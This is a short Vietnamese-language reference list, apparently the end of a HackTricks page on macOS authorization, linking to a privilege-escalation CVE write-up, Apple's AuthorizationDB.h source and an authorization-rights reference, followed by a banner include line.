+- [8] [CVE-2019-8805: Leo thang đặc quyền trong khung Apple EndpointSecurity (SecureLayer7)](https://blog.securelayer7.net/applied-endpointsecurity-framework-previlege-escalation/?utm_source=pocket_shared)
+- [9] [Nguồn mở của Apple — AuthorizationDB.h](https://github.com/aosm/Security/blob/master/Security/libsecurity_authorization/lib/AuthorizationDB.h)
+- [10] [Tài liệu tham khảo về quyền ủy quyền (dssw.co.uk)](https://www.dssw.co.uk/reference/authorization-rights/)
 
 {{#include ../../../../../banners/hacktricks-training.md}}
